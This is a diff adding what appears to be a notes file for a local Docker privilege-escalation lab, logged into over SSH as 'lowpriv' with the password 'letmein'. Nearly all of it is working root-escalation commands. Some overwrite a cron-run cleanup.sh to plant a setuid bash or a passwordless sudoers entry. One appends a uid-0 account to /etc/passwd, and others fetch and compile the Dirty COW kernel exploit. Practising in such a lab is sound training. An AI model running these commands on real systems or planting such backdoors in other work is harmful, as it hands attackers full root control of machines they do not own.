@@ -1,0 +1,28 @@
+# Build (only needed first time or after Dockerfile changes)
+docker compose build
+
+# Start in background
+docker compose up -d
+
+# Connect via SSH
+ssh lowpriv@localhost -p 2222
+# password: letmein
+
+
+echo '#!/bin/bash' > /usr/local/bin/cleanup.sh
+echo 'cp /bin/bash /tmp/bash && chmod +s /tmp/bash' >> /usr/local/bin/cleanup.sh
+/tmp/bash -p
+whoami
+
+echo '#!/bin/bash' > /usr/local/bin/cleanup.sh
+echo 'echo "lowpriv ALL=(ALL) NOPASSWD:ALL" >> /etc/sudoers' >> /usr/local/bin/cleanup.sh
+
+
+# copy the output, e.g. $1$abcxyz$longhashhere
+
+echo 'highpriv:$1$abcxyz$longhashhere:0:0::/root:/bin/bash' >> /etc/passwd
+
+# As lowpriv
+uname -a                          # confirm ~4.4.x kernel
+wget https://www.exploit-db.com/download/40839 -O dirtycow.c
+gcc -pthread dirtycow.c -o dcow
